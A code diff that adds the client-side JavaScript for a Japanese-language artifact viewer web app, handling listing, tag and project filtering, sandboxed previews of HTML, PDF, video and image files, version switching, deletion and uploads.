@@ -1,0 +1,953 @@
+addEventListener("pointerdown", () => document.documentElement.classList.add("ptr"), true);
+addEventListener("keydown", e => { if (e.key === "Tab") document.documentElement.classList.remove("ptr"); }, true);
+// A button that gets focus while using touch or a mouse (a tap, dialog.show() picking its first button, focus coming back on close)
+// lets go of it, so no ring of any kind stays on it.
+addEventListener("focusin", e => { if (document.documentElement.classList.contains("ptr") && e.target.matches?.("button")) e.target.blur(); }, true);
+const $ = s => document.querySelector(s);
+const el = (tag, props = {}, ...kids) => { const e = Object.assign(document.createElement(tag), props); e.append(...kids); return e; };
+
+// Static SVG strings only. Never interpolate artifact data into innerHTML (this is the privileged origin).
+const P = 'fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" viewBox="0 0 24 24"';
+const ICONS = {
+  html: `<svg ${P}><path d="M8 8l-4 4 4 4M16 8l4 4-4 4M13.5 5l-3 14"/></svg>`,
+  video: `<svg viewBox="0 0 24 24" fill="currentColor"><path d="M8 5.5v13a1 1 0 0 0 1.5.86l10.4-6.5a1 1 0 0 0 0-1.72L9.5 4.64A1 1 0 0 0 8 5.5z"/></svg>`,
+  pdf: `<svg ${P}><path d="M14 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V8z"/><path d="M14 3v5h5M9 13h6M9 17h4"/></svg>`,
+  image: `<svg ${P}><rect x="3" y="4" width="18" height="16" rx="3"/><circle cx="9" cy="10" r="1.8"/><path d="M21 16l-5-5-9 9"/></svg>`,
+  doc: `<svg ${P}><path d="M14 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V8z"/><path d="M14 3v5h5M8.5 17v-5l2 2.5 2-2.5v5M16 12v5m-1.5-1.5L16 17l1.5-1.5"/></svg>`,
+  file: `<svg ${P}><path d="M14 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V8z"/><path d="M14 3v5h5"/></svg>`,
+  reload: `<svg ${P}><path d="M20 11a8 8 0 1 0-2.3 5.7M20 4v7h-7"/></svg>`,
+  open: `<svg ${P}><path d="M14 4h6v6M20 4l-9 9M18 14v4a2 2 0 0 1-2 2H6a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4"/></svg>`,
+  trash: `<svg ${P}><path d="M4 7h16M10 11v6M14 11v6M6 7l1 12a2 2 0 0 0 2 2h6a2 2 0 0 0 2-2l1-12M9 7V4h6v3"/></svg>`,
+  back: `<svg ${P}><path d="M15 5l-7 7 7 7"/></svg>`,
+  up: `<svg ${P}><path d="M5 15l7-7 7 7"/></svg>`,
+  down: `<svg ${P}><path d="M5 9l7 7 7-7"/></svg>`,
+  next: `<svg ${P}><path d="M9 5l7 7-7 7"/></svg>`,
+  side: `<svg ${P}><rect x="3" y="4" width="18" height="16" rx="3"/><path d="M9.5 4v16"/></svg>`,
+  all: `<svg ${P}><rect x="4" y="4" width="6.5" height="6.5" rx="1.5"/><rect x="13.5" y="4" width="6.5" height="6.5" rx="1.5"/><rect x="4" y="13.5" width="6.5" height="6.5" rx="1.5"/><rect x="13.5" y="13.5" width="6.5" height="6.5" rx="1.5"/></svg>`,
+  sparkle: `<svg ${P}><path d="M11 3.5l1.9 5.1 5.1 1.9-5.1 1.9L11 17.5l-1.9-5.1L4 10.5l5.1-1.9z"/><path d="M18.5 14.5l.8 2.2 2.2.8-2.2.8-.8 2.2-.8-2.2-2.2-.8 2.2-.8z"/></svg>`,
+  search: `<svg ${P}><circle cx="11" cy="11" r="7"/><path d="M20 20l-3.5-3.5"/></svg>`,
+  add: `<svg ${P}><path d="M12 5v14M5 12h14"/></svg>`,
+  gear: `<svg ${P}><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.7 1.7 0 0 0 .3 1.8l.1.1a2 2 0 1 1-2.8 2.8l-.1-.1a1.7 1.7 0 0 0-1.8-.3 1.7 1.7 0 0 0-1 1.5V21a2 2 0 1 1-4 0v-.1a1.7 1.7 0 0 0-1.1-1.5 1.7 1.7 0 0 0-1.8.3l-.1.1a2 2 0 1 1-2.8-2.8l.1-.1a1.7 1.7 0 0 0 .3-1.8 1.7 1.7 0 0 0-1.5-1H3a2 2 0 1 1 0-4h.1a1.7 1.7 0 0 0 1.5-1.1 1.7 1.7 0 0 0-.3-1.8l-.1-.1a2 2 0 1 1 2.8-2.8l.1.1a1.7 1.7 0 0 0 1.8.3H9a1.7 1.7 0 0 0 1-1.5V3a2 2 0 1 1 4 0v.1a1.7 1.7 0 0 0 1 1.5 1.7 1.7 0 0 0 1.8-.3l.1-.1a2 2 0 1 1 2.8 2.8l-.1.1a1.7 1.7 0 0 0-.3 1.8V9a1.7 1.7 0 0 0 1.5 1H21a2 2 0 1 1 0 4h-.1a1.7 1.7 0 0 0-1.5 1z"/></svg>`,
+  share: `<svg ${P}><path d="M12 15V3M8 7l4-4 4 4M7 11H6a2 2 0 0 0-2 2v6a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2v-6a2 2 0 0 0-2-2h-1"/></svg>`,
+  edit: `<svg ${P}><path d="M4 20h4L19 9a2.8 2.8 0 0 0-4-4L4 16z"/><path d="M13.5 6.5l4 4"/></svg>`,
+};
+const icon = name => { const s = el("span", { className: "ic" }); s.innerHTML = ICONS[name]; return s; };
+for (const [sel, name] of [["#gear", "gear"], ["#add", "add"], ["#reload", "reload"], ["#full", "open"], ["#share", "share"], ["#edit", "edit"], ["#del", "trash"], ["#ask", "sparkle"], ["#ai-min", "down"], ["#back", "back"], ["#side", "side"]]) $(sel).append(icon(name));
+$("[data-icon=search]").innerHTML = ICONS.search;
+
+const KINDS = { HTML: ["html", "#ff6b3d"], 動画: ["video", "#8b5cf6"], PDF: ["pdf", "#e5484d"], Markdown: ["doc", "#3b82f6"], 画像: ["image", "#30a46c"], ファイル: ["file", "#8e8e93"] };
+const kind = f => /\.html?$/i.test(f) ? "HTML" : /\.(mp4|mov|m4v|webm)$/i.test(f) ? "動画" : /\.pdf$/i.test(f) ? "PDF" : /\.(md|markdown)$/i.test(f) ? "Markdown" : /\.(png|jpe?g|gif|webp|svg)$/i.test(f) ? "画像" : "ファイル";
+const capsule = k => { const c = el("div", { className: "lead cap" }, icon(KINDS[k][0])); c.style.setProperty("--k", KINDS[k][1]); return c; };
+
+const rtf = new Intl.RelativeTimeFormat("ja", { numeric: "auto" });
+function ago(iso) {
+  const s = (Date.now() - new Date(iso)) / 1000;
+  if (s < 60) return "たった今";
+  if (s < 3600) return rtf.format(-Math.floor(s / 60), "minute");
+  if (s < 86400) return rtf.format(-Math.floor(s / 3600), "hour");
+  if (s < 7 * 86400) return rtf.format(-Math.floor(s / 86400), "day");
+  return new Date(iso).toLocaleDateString("ja", { month: "short", day: "numeric" });
+}
+function group(iso) {
+  const day = d => new Date(d).setHours(0, 0, 0, 0);
+  const n = Math.round((day(Date.now()) - day(iso)) / 86400000);
+  return n <= 0 ? "今日" : n === 1 ? "昨日" : n < 7 ? "7日以内" : "それ以前";
+}
+
+let filesURL = "", items = [], shown = "", srcFor = "";
+// The artifact being viewed. Kept apart from items, which a search or tag filter may exclude it from.
+let cur = null;
+// AI に聞く (see aiAsk): status from the server, the version the talk is about, its turns, the running answer
+let aiSt = null, aiFor = "", aiHist = [], aiCtl = null;
+let gone = ""; // an artifact found deleted elsewhere (fetchOne): not asked for again
+
+// all: every artifact; items: all narrowed by the search text and picked tags (client-side, one fetch).
+let loadSeq = 0, all = [], sugs = [];
+const picked = new Set();
+// Project filter: "" all, NONE no project (a name can't hold a newline), else that project. Remembered on this device.
+const NONE = "\n";
+let proj = "", loaded = false;
+try { proj = localStorage.getItem("artitail.project") || ""; } catch {}
+function setProj(p) { proj = p; try { localStorage.setItem("artitail.project", p); } catch {} apply(); }
+// "tailscale_archifact" → TA, "sharp-vision" → SV, "artitail" → AR, "図解" → 図
+function projBadge(p) {
+  const w = p.split(/[-_.\s]+/).filter(Boolean);
+  const t = w.length > 1 ? [...w[0]][0] + [...w[1]][0] : [...p].slice(0, /^[\x21-\x7e]/.test(p) ? 2 : 1).join("");
+  let h = 0;
+  for (const c of p.toLowerCase()) h = (h * 31 + c.codePointAt(0)) % 360;
+  const b = el("span", { className: "proj", textContent: t.toUpperCase(), title: p });
+  b.style.setProperty("--h", h);
+  b.setAttribute("aria-hidden", "true");
+  return b;
+}
+const inProj = a => !proj || (proj === NONE ? !a.project : a.project === proj);
+// After an upload or a move, keep the artifact in sight: switch to its project if the filter hides it
+const follow = a => { if (a && !inProj(a)) setProj(a.project || NONE); };
+// The menu opens under the button (fixed: the popover is in the top layer, outside the list's layout)
+$("#projm").addEventListener("beforetoggle", e => {
+  if (e.newState !== "open") return;
+  const b = $("#proj").getBoundingClientRect();
+  Object.assign($("#projm").style, { left: b.left + "px", top: b.bottom + 4 + "px", minWidth: b.width + "px" });
+});
+function clearTags() { picked.clear(); apply(); }
+function pickTag(t) { picked.add(t); $("#q").value = ""; apply(); }
+function apply() {
+  const raw = $("#q").value.trim().toLowerCase();
+  // "#foo" looks for tags only; plain text also searches titles, descriptions, the kind (PDF, 画像…) and the entry's file name.
+  const tagOnly = raw.startsWith("#"), q = raw.replace(/^#/, "");
+  const pn = new Map();
+  for (const a of all) pn.set(a.project || NONE, (pn.get(a.project || NONE) || 0) + 1);
+  if (loaded && proj && !pn.has(proj)) { proj = ""; try { localStorage.setItem("artitail.project", ""); } catch {} } // its last artifact went
+  const names = [...pn.keys()].filter(p => p !== NONE).sort((x, y) => x.localeCompare(y, "ja"));
+  $("#proj").hidden = !names.length && !proj;
+  const badge = p => p === NONE ? el("span", { className: "proj none" }) : p ? projBadge(p) : el("span", { className: "proj blank" }, icon("all"));
+  const label = p => p === NONE ? "プロジェクトなし" : p || "すべてのプロジェクト";
+  const count = p => p ? pn.get(p) || 0 : all.length;
+  $("#projm").replaceChildren(...["", ...names, NONE].map(p => {
+    const b = el("button", { type: "button", role: "menuitemradio", onclick: () => { $("#projm").hidePopover(); setProj(p); } },
+      badge(p), el("span", { textContent: label(p) }), el("span", { className: "n", textContent: count(p) }));
+    b.setAttribute("aria-checked", String(p === proj));
+    if (p === proj) b.setAttribute("aria-current", "true");
+    return b;
+  }));
+  $("#proj").replaceChildren(badge(proj), el("span", { className: "pl", textContent: `${label(proj)}（${count(proj)}）` }), icon("down"));
+  items = all.filter(a => inProj(a) && [...picked].every(t => (a.tags || []).includes(t)) &&
+    (tagOnly || !q || [a.title, a.description || "", (a.tags || []).join(" "), kind(a.entry), a.entry, a.project || ""].join("\n").toLowerCase().includes(q)));
+  const n = new Map();
+  for (const a of all) for (const t of a.tags || []) n.set(t, (n.get(t) || 0) + 1);
+  sugs = raw ? [...n.keys()].filter(t => !picked.has(t) && t.toLowerCase().includes(q))
+    .sort((x, y) => n.get(y) - n.get(x) || x.localeCompare(y, "ja")).map(t => [t, n.get(t)]) : [];
+  $("#tags").hidden = !picked.size;
+  $("#tags").replaceChildren(...[...picked].map(t => {
+    const b = el("button", { onclick: () => { picked.delete(t); apply(); } }, el("span", { textContent: "#" + t }), el("b", { textContent: "×" }));
+    b.setAttribute("aria-label", `#${t} の絞り込みを解除`);
+    return b;
+  }));
+  render(); show();
+}
+async function load() {
+  const seq = ++loadSeq;
+  try {
+    const r = await fetch("/api/artifacts");
+    if (!r.ok) throw new Error(r.status);
+    const j = await r.json();
+    if (seq !== loadSeq) return; // a newer refresh started; its result wins
+    filesURL = j.files_url; all = j.artifacts; loaded = true; $("#ver-app").textContent = j.version || "";
+    if (cur && !all.some(x => x.id === cur.id)) fetchOne(cur.id); // still there, or deleted elsewhere?
+    $("#offline").hidden = true;
+  } catch {
+    if (seq !== loadSeq) return;
+    // Keep showing what we had; the usual cause is Tailscale being off on this device.
+    $("#offline").hidden = false;
+    return;
+  }
+  apply();
+}
+
+const fileURL = (id, version, f) => `${filesURL}/${id}/v${version}/${f.split("/").map(encodeURIComponent).join("/")}`;
+
+// Leading visual: an image file in the artifact (e.g. a poster), else the video's first frame, else a kind capsule.
+// ponytail: client-side thumbnails, no server rendering; add generated thumbnails (ffmpeg/headless) if HTML previews matter.
+// Reuse leading visuals across refreshes: recreating a <video> thumbnail makes iOS reload it and sometimes paint nothing.
+const leads = new Map();
+function lead(a) {
+  const key = a.id + "/" + a.version;
+  if (!leads.has(key)) leads.set(key, makeLead(a));
+  return leads.get(key);
+}
+function makeLead(a) {
+  const img = a.files.find(f => kind(f) === "画像");
+  if (img) return el("div", { className: "lead" }, el("img", { src: fileURL(a.id, a.version, img), alt: "", loading: "lazy" }));
+  if (kind(a.entry) === "動画") {
+    // Server-rendered still (cached forever per version). Without ffmpeg on the server it 404s; fall back to the video's first frame.
+    const box = el("div", { className: "lead" });
+    const img = el("img", { src: `/api/artifacts/${a.id}/thumb?v=${a.version}`, alt: "", loading: "lazy" });
+    img.onerror = () => img.replaceWith(el("video", { src: fileURL(a.id, a.version, a.entry) + "#t=0.1", muted: true, playsInline: true, preload: "metadata" }));
+    box.append(img);
+    return box;
+  }
+  return capsule(kind(a.entry));
+}
+
+// Row tags: the first two, then "+N" that unfolds the rest in place (rows keep one height).
+// Pills sit inside the row's link: stop both the bubbling and the navigation.
+const stop = f => e => { e.preventDefault(); e.stopPropagation(); f(e); };
+const tagPill = t => el("span", { className: "pill tag", textContent: t, title: `#${t} で絞り込み`, onclick: stop(() => pickTag(t)) });
+function tagPills(tags) {
+  if (tags.length <= 2) return tags.map(tagPill);
+  const more = el("span", { className: "pill tag more", textContent: "+" + (tags.length - 2), title: "残りのタグを表示",
+    onclick: stop(() => { more.parentElement.classList.add("open"); more.replaceWith(...tags.slice(2).map(tagPill)); }) });
+  return [...tags.slice(0, 2).map(tagPill), more];
+}
+
+// Rebuilt only on load (not on selection) so video thumbnails aren't refetched.
+function render() {
+  const rows = [];
+  if (sugs.length) rows.push(el("li", { className: "group", textContent: "タグ" }),
+    ...sugs.map(([t, c]) => el("li", { className: "sug" }, el("button", { onclick: () => pickTag(t) },
+      el("span", { className: "h", textContent: "#" }), el("span", { textContent: t }), el("span", { className: "n", textContent: c })))));
+  let g = "";
+  for (const a of items) { // server sorts newest first, so groups come out in order
+    if (group(a.updated) !== g) rows.push(el("li", { className: "group", textContent: g = group(a.updated) }));
+    rows.push(el("li", {}, el("a", { href: "#" + a.id },
+      lead(a),
+      el("div", { className: "info" },
+        el("div", { className: "t", textContent: a.title }),
+        el("div", { className: "m" }, ...(!proj && a.project ? [projBadge(a.project), el("span", { className: "pn", textContent: a.project })] : []), ...tagPills(a.tags || []),
+          el("span", { textContent: `${kind(a.entry)}${a.version > 1 ? " · v" + a.version : ""}` }))),
+      el("span", { className: "when", textContent: ago(a.updated) }))));
+  }
+  if (!items.length && !sugs.length) rows.push(el("li", { className: "empty" }, capsule("ファイル"),
+    el("div", { textContent: $("#q").value.trim() ? "見つかりません" : picked.size ? "このタグの成果物はありません" : proj ? "このプロジェクトの成果物はありません" : "エージェントに publish_artifact を頼むと、ここに並びます" })));
+  $("#items").replaceChildren(...rows);
+}
+
+// URL hash: #<id> (latest, follows new versions) or #<id>/v<N>.
+function parseHash() {
+  const [id, v] = location.hash.slice(1).split("/");
+  return { id, v: v && /^v\d+$/.test(v) ? +v.slice(1) : 0 };
+}
+
+function mark() {
+  const cur = "#" + parseHash().id;
+  for (const a of document.querySelectorAll("#items a")) a.getAttribute("href") === cur ? a.setAttribute("aria-current", "true") : a.removeAttribute("aria-current");
+}
+
+function emptyViewer(text) {
+  $("#body").replaceChildren(el("div", { className: "empty" }, capsule("ファイル"), el("div", { textContent: text })));
+}
+
+function show() {
+  const { id, v: want } = parseHash();
+  document.body.classList.toggle("open", !!id);
+  mark();
+  const a = cur = all.find(x => x.id === id) || (cur && cur.id === id ? cur : null);
+  if (id && !a && gone !== id) fetchOne(id);
+  const ver = a && a.versions.find(x => x.version === (want || a.version));
+  $("#del").hidden = $("#edit").hidden = $("#share").hidden = $("#full").hidden = !ver;
+  const aiKey = ver ? `${a.id}/${ver.version}` : "";
+  if (aiKey !== aiFor) { aiReset(aiKey); $("#ai").close(); } // the talk belongs to one version
+  $("#ask").hidden = !ver || !(aiSt?.on && aiSt.available && aiSt.owner);
+  if ($("#ask").hidden && $("#ai").open) $("#ai").close();
+  // HTML, Markdown and SVG can also be read as text. On until another artifact is opened.
+  const canSrc = ver && (["HTML", "Markdown"].includes(kind(ver.entry)) || /\.svg$/i.test(ver.entry));
+  const src = canSrc && srcFor === a.id;
+  $("#src").hidden = !canSrc;
+  $("#src").setAttribute("aria-pressed", String(!!src));
+  // Rebuilt on every show so a version published while viewing an old one appears.
+  $("#ver").hidden = !a || a.versions.length < 2;
+  if (a) $("#ver").replaceChildren(...a.versions.slice().reverse().map(x =>
+    el("option", { value: x.version, selected: x === ver, textContent: `v${x.version}${x.version === a.version ? "（最新）" : ""} · ${new Date(x.created).toLocaleDateString("ja", { month: "short", day: "numeric" })}` })));
+  if (!ver) {
+    shown = ""; $("#vt").textContent = ""; $("#vsub").textContent = ""; $("#full").removeAttribute("href");
+    emptyViewer(id ? "見つかりません" : "左の一覧から選んでください");
+    return;
+  }
+  $("#vt").textContent = a.title;
+  const pics = ver.files.filter(f => kind(f) === "画像").length;
+  $("#vsub").replaceChildren(...(a.project ? [projBadge(a.project)] : []), [kind(ver.entry) === "画像" && pics > 1 ? `画像 ${pics} 枚` : kind(ver.entry), `v${ver.version}`, ago(ver.created), ver.created_by, a.project, ...(a.tags || [])].filter(Boolean).join(" · "));
+  // Don't rebuild the viewer on refresh (would restart a playing video) unless the version changed.
+  if (shown === a.id + "/" + ver.version + (src ? "/src" : "")) return;
+  shown = a.id + "/" + ver.version + (src ? "/src" : "");
+  if (src) {
+    // The server's page of the escaped text: no scripts, nothing of the artifact runs
+    const u = fileURL(a.id, ver.version, ver.entry) + "?source";
+    $("#full").href = u;
+    const f = el("iframe", { src: u, title: a.title + "（ソース）" });
+    f.setAttribute("sandbox", "");
+    $("#body").replaceChildren(f);
+    return;
+  }
+  // Markdown is viewed through the server's script-free rendering.
+  const url = fileURL(a.id, ver.version, ver.entry) + (kind(ver.entry) === "Markdown" ? "?render" : "");
+  $("#full").href = url;
+  let v;
+  switch (kind(ver.entry)) {
+    case "HTML": case "Markdown": v = el("iframe", { src: url, title: a.title }); v.setAttribute("sandbox", "allow-scripts allow-forms allow-popups allow-modals allow-downloads"); break;
+    // #t=0.1 makes iOS paint the first frame instead of a black box before play.
+    case "動画": v = el("video", { src: url + "#t=0.1", controls: true, playsInline: true, preload: "metadata" }); break;
+    case "画像": {
+      // Several photos uploaded together: show them all, in order, not only the entry
+      // in upload order: image, image-2, … (the server sorts image-2.jpg before image.jpg)
+      const stem = f => f.replace(/\.[^./]*$/, "");
+      const imgs = ver.files.filter(f => kind(f) === "画像").sort((x, y) => stem(x).localeCompare(stem(y), undefined, { numeric: true }));
+      v = imgs.length < 2 ? el("img", { src: url, alt: a.title }) : gallery(imgs.map(f => fileURL(a.id, ver.version, f)), imgs);
+      break;
+    }
+    // iPhone Safari shows a PDF in a frame as one still page (or nothing): on touch screens, open it in the
+    // system's own PDF viewer instead (pages, zoom, search, share).
+    case "PDF": v = matchMedia("(pointer: coarse)").matches
+      // iOS can't show a PDF in a frame, but Safari draws its first page as an image: a glance at what it is
+      ? el("div", { className: "empty pdf" },
+          el("a", { href: url, target: "_blank", rel: "noopener" },
+            el("img", { src: url, alt: "", onerror: e => e.target.remove() })),
+          el("div", { textContent: ver.entry }),
+          el("a", { className: "openbtn", href: url, target: "_blank", rel: "noopener", textContent: "PDF を開く" }))
+      : el("iframe", { src: url, title: a.title }); break;
+    default: v = el("div", { className: "empty" }, capsule("ファイル"), el("a", { href: url, textContent: ver.entry, target: "_blank", style: "color:var(--link)" }));
+  }
+  $("#body").replaceChildren(v);
+}
+
+$("#retry").addEventListener("click", load);
+$("#src").addEventListener("click", () => { srcFor = srcFor === cur?.id ? "" : cur?.id || ""; show(); });
+// Several photos, one under another. Tap one: the viewer opens on it.
+function gallery(srcs, names) {
+  const g = el("div", { className: "gallery" }, ...srcs.map((src, i) =>
+    el("img", { src, alt: names[i], loading: "lazy", onclick: () => viewPhotos(i) })));
+  const go = dir => {
+    // where each photo starts (8px above it: the list's padding); the next start below the view's top, or the last above it
+    const top = g.scrollTop, at = [...g.children].map(p => p.offsetTop - 8);
+    const to = dir > 0 ? at.find(y => y > top + 2) : at.findLast(y => y < top - 2);
+    g.scrollTo({ top: to ?? (dir > 0 ? g.scrollHeight : 0), behavior: "smooth" });
+  };
+  const up = el("button", { type: "button", className: "more up", onclick: () => go(-1) }, icon("up"));
+  const down = el("button", { type: "button", className: "more down", onclick: () => go(1) }, icon("down"));
+  up.setAttribute("aria-label", "前の写真へ");
+  down.setAttribute("aria-label", "次の写真へ");
+  const mark = () => {
+    up.hidden = g.scrollTop < 4;
+    down.hidden = g.scrollTop + g.clientHeight > g.scrollHeight - 4;
+  };
+  g.addEventListener("scroll", mark, { passive: true });
+  // heights are known only as photos load, and the stage can change size
+  g.addEventListener("load", mark, true);
+  new ResizeObserver(mark).observe(g);
+  return el("div", { className: "gwrap" }, g, up, down);
+}
+// Photo viewer for several photos: swipe (or ← →) between them, starting at photo i
+function viewPhotos(i) {
+  const pics = [...document.querySelectorAll("#body .gallery img")];
+  if (!pics.length) return;
+  const s = $("#lb-s");
+  s.replaceChildren(...pics.map(p => el("img", { src: p.src, alt: p.alt, loading: "lazy" })));
+  $("#lb").showModal();
+  s.scrollLeft = i * s.clientWidth;
+  lbShow();
+}
+const lbAt = () => Math.round($("#lb-s").scrollLeft / ($("#lb-s").clientWidth || 1));
+function lbShow() {
+  const imgs = $("#lb-s").children, i = Math.min(lbAt(), imgs.length - 1);
+  $("#lb-n").textContent = `${i + 1} / ${imgs.length}`;
+  $("#lb-orig").href = imgs[i].src;
+  $("#lb-prev").hidden = i === 0;
+  $("#lb-next").hidden = i === imgs.length - 1;
+}
+const lbGo = d => { const s = $("#lb-s"); s.scrollTo({ left: (lbAt() + d) * s.clientWidth, behavior: "smooth" }); };
+$("#lb-prev").append(icon("back"));
+$("#lb-next").append(icon("next"));
+$("#lb-prev").addEventListener("click", () => lbGo(-1));
+$("#lb-next").addEventListener("click", () => lbGo(1));
+$("#lb-s").addEventListener("scroll", lbShow, { passive: true });
+$("#lb-x").addEventListener("click", () => $("#lb").close());
+$("#lb").addEventListener("keydown", e => {
+  if (e.key !== "ArrowLeft" && e.key !== "ArrowRight") return;
+  e.preventDefault();
+  lbGo(e.key === "ArrowRight" ? 1 : -1);
+});
+$("#lb").addEventListener("close", () => $("#lb-s").replaceChildren());
+// With several photos, "open" opens the viewer on the photo in view (you can swipe from there), not a new tab
+$("#full").addEventListener("click", e => {
+  const g = $("#body .gallery");
+  if (!g) return;
+  e.preventDefault();
+  const top = g.getBoundingClientRect().top;
+  const i = [...g.children].findIndex(x => { const r = x.getBoundingClientRect(); return (r.top + r.bottom) / 2 > top; });
+  viewPhotos(Math.max(i, 0));
+});
+addEventListener("keydown", e => { if (e.key === "Escape" && picked.size && !$("#q").value && !$("dialog[open]:modal")) clearTags(); });
+$("#q").addEventListener("input", apply);
+// Enter takes the top tag suggestion.
+$("#q").addEventListener("keydown", e => { if (enter(e) && sugs.length) { e.preventDefault(); pickTag(sugs[0][0]); } });
+$("#back").addEventListener("click", () => { location.hash = ""; });
+
+// Sidebar collapse (two-pane only). Remembered per device; storage may be unavailable, which is fine.
+function setCollapsed(on) {
+  document.body.classList.toggle("collapsed", on);
+  $("#side").setAttribute("aria-label", on ? "サイドバーを表示" : "サイドバーを隠す");
+  $("#side").setAttribute("aria-expanded", String(!on));
+  try { localStorage.setItem("artitail.collapsed", on ? "1" : ""); } catch {}
+}
+try { setCollapsed(localStorage.getItem("artitail.collapsed") === "1"); } catch { setCollapsed(false); }
+$("#side").addEventListener("click", () => setCollapsed(!document.body.classList.contains("collapsed")));
+addEventListener("keydown", e => { if ((e.metaKey || e.ctrlKey) && e.key === "\\") { e.preventDefault(); setCollapsed(!document.body.classList.contains("collapsed")); } });
+$("#reload").addEventListener("click", async () => { $("#reload").classList.add("spin"); try { await load(); } finally { $("#reload").classList.remove("spin"); } });
+// Standalone PWAs have no reload button; refresh whenever the app comes back to the foreground.
+document.addEventListener("visibilitychange", () => { if (document.visibilityState === "visible") load(); });
+addEventListener("hashchange", show);
+// ↑/↓ or j/k move through the list (not while typing).
+addEventListener("keydown", e => {
+  if (e.metaKey || e.ctrlKey || e.altKey || $("dialog[open]:modal") || /^(INPUT|SELECT|TEXTAREA|VIDEO)$/.test(document.activeElement?.tagName)) return;
+  const d = { ArrowDown: 1, j: 1, ArrowUp: -1, k: -1 }[e.key];
+  if (!d || !items.length) return;
+  e.preventDefault();
+  const i = items.findIndex(x => x.id === parseHash().id);
+  const next = items[Math.min(items.length - 1, Math.max(0, i < 0 ? 0 : i + d))];
+  location.hash = next.id;
+  document.querySelector(`#items a[href="#${next.id}"]`)?.scrollIntoView({ block: "nearest" });
+});
+async function fetchOne(id) {
+  const r = await fetch("/api/artifacts/" + encodeURIComponent(id)).catch(() => null);
+  if (parseHash().id !== id) return;
+  if (r?.status === 404) { gone = id; cur = null; show(); return; } // deleted elsewhere
+  if (!r?.ok) return;
+  cur = (await r.json()).artifact;
+  show();
+}
+$("#ver").addEventListener("change", e => {
+  const a = cur;
+  if (!a) return;
+  location.hash = a.id + (+e.target.value === a.version ? "" : "/v" + e.target.value);
+});
+// With several versions, deleting the one shown is the default; all of them is the other choice.
+// What to delete is fixed when the dialog opens.
+let rmTarget = null;
+$("#del").addEventListener("click", () => {
+  const a = cur;
+  if (!a) return;
+  const v = a.versions.length > 1 ? +$("#ver").value || a.version : 0;
+  rmTarget = { id: a.id, v };
+  $("#rm-what").textContent = `「${a.title}」`;
+  $("#rm-mode").hidden = !v;
+  $("#rm-one-t").textContent = `この版（v${v}）だけ`;
+  $("#rm-one").checked = true;
+  $("#rm-err").textContent = "";
+  $("#rm-go").disabled = false;
+  $("#rm").showModal();
+});
+$("#rm-go").addEventListener("click", async () => {
+  const t = rmTarget;
+  if (!t || $("#rm-go").disabled) return;
+  const one = t.v && $("#rm-one").checked;
+  $("#rm-go").disabled = true;
+  const r = await fetch(`/api/artifacts/${t.id}${one ? "/versions/" + t.v : ""}`, { method: "DELETE" }).catch(() => null);
+  if (!r?.ok) {
+    $("#rm-err").textContent = "削除できませんでした：" + (r ? (await r.text()).trim() || r.status : "接続できません");
+    $("#rm-go").disabled = false;
+    return;
+  }
+  $("#rm").close();
+  if (one) cur = (await r.json()).artifact;
+  location.hash = one ? t.id : ""; // after one version: the latest that is left
+  load();
+});
+$("#rm-no").addEventListener("click", () => $("#rm").close());
+$("#rm").addEventListener("close", () => { rmTarget = null; });
+
+// Manual upload: "+" (on iPhone: files, photos) or a drop anywhere (Mac; folders too). The server checks names and paths.
+// The target of a new version is fixed when the dialog opens (keys can't change it meanwhile).
+let upFiles = [], upTarget = null, xhr = null;
+// Enter that isn't the IME confirming a conversion (Safari sends that one after compositionend, as keyCode 229)
+const enter = e => e.key === "Enter" && !e.isComposing && e.keyCode !== 229;
+// Tags as chips: Enter (or typing , 、) adds what was typed, × or Backspace in the empty field takes one off.
+// Known tags are offered as buttons under the field (iOS Safari shows no datalist), narrowed by what is typed.
+function tagBox(input) {
+  let tags = [], known = [];
+  const sug = el("div", { className: "tagsug" });
+  input.parentElement.after(sug);
+  const hint = () => {
+    const q = input.value.trim().toLowerCase();
+    sug.replaceChildren(...known.filter(t => !tags.includes(t) && t.toLowerCase().includes(q)).slice(0, 12).map(t =>
+      el("button", { type: "button", textContent: "+ #" + t, onclick: () => { input.value = ""; tags.push(t); draw(); input.focus(); } })));
+  };
+  const draw = () => {
+    for (const b of input.parentElement.querySelectorAll("button")) b.remove();
+    input.before(...tags.map(t => {
+      const b = el("button", { type: "button", onclick: () => { tags = tags.filter(x => x !== t); draw(); input.focus(); } }, el("span", { textContent: "#" + t }), el("b", { textContent: "×" }));
+      b.setAttribute("aria-label", `#${t} を外す`);
+      return b;
+    }));
+    hint();
+  };
+  const commit = () => {
+    for (const t of input.value.split(/[,、]/).map(s => s.trim()).filter(Boolean)) if (!tags.includes(t)) tags.push(t);
+    input.value = "";
+    draw();
+  };
+  input.addEventListener("keydown", e => {
+    if (enter(e)) { e.preventDefault(); commit(); }
+    else if (e.key === "Backspace" && !input.value && tags.length) { tags.pop(); draw(); }
+  });
+  input.addEventListener("input", () => { if (/[,、]/.test(input.value)) commit(); else hint(); });
+  input.parentElement.addEventListener("click", e => { if (e.target === input.parentElement) input.focus(); });
+  return {
+    set(list) { tags = [...list]; input.value = ""; known = [...new Set(all.flatMap(a => a.tags || []))].sort(); draw(); },
+    get() { commit(); return tags; }, // what is still typed counts too
+  };
+}
+const upTags = tagBox($("#up-tags")), edTags = tagBox($("#ed-tags"));
+// Project: one name, typed or picked from the existing ones (buttons, as for tags). Empty: none.
+function projBox(input) {
+  const sug = el("div", { className: "tagsug" });
+  input.parentElement.after(sug);
+  const hint = () => {
+    const q = input.value.trim().toLowerCase();
+    const names = [...new Set(all.map(a => a.project).filter(Boolean))].sort((x, y) => x.localeCompare(y, "ja"));
+    // Narrowed while typing; a name already chosen offers the others
+    const exact = names.some(p => p.toLowerCase() === q);
+    sug.replaceChildren(...names.filter(p => p.toLowerCase() !== q && (exact || p.toLowerCase().includes(q))).slice(0, 12)
+      .map(p => el("button", { type: "button", textContent: p, onclick: () => { input.value = p; hint(); } })));
+  };
+  input.addEventListener("input", hint);
+  return v => { input.value = v; hint(); };
+}
+const upProj = projBox($("#up-proj")), edProj = projBox($("#ed-proj"));
